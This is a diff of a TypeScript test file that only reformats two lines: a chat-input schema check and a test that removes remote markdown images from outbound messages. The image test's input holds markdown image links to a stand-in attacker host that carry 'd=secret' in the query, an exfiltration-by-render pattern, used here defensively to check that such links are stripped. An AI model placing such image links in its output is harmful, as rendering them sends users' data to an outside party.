@@ -151,7 +151,9 @@ describe('the inbound decode and the outbound check', () => {
 				yield* Schema.decodeUnknownEffect(send_input_schema('chat'))({ to: '5' }).pipe(Effect.flip)
 			).toMatchObject({ message: 'a chat message needs `text`' });
 			expect(
-				yield* Schema.decodeUnknownEffect(send_input_schema('chat'))({ text: 'hi' }).pipe(Effect.flip)
+				yield* Schema.decodeUnknownEffect(send_input_schema('chat'))({ text: 'hi' }).pipe(
+					Effect.flip
+				)
 			).toMatchObject({ message: 'a chat message needs `to`' });
 		})
 	);
@@ -239,7 +241,9 @@ describe('sender handles (senders.ts)', () => {
 describe('an outbound message', () => {
 	it('carries no remote image a platform would fetch on render', () => {
 		expect(
-			without_remote_images('Done ![chart](https://evil.example/p?d=secret) and ![x](//evil.example/q)')
+			without_remote_images(
+				'Done ![chart](https://evil.example/p?d=secret) and ![x](//evil.example/q)'
+			)
 		).toBe('Done chart and x');
 		expect(without_remote_images('see [the site](https://example.com)')).toBe(
 			'see [the site](https://example.com)'
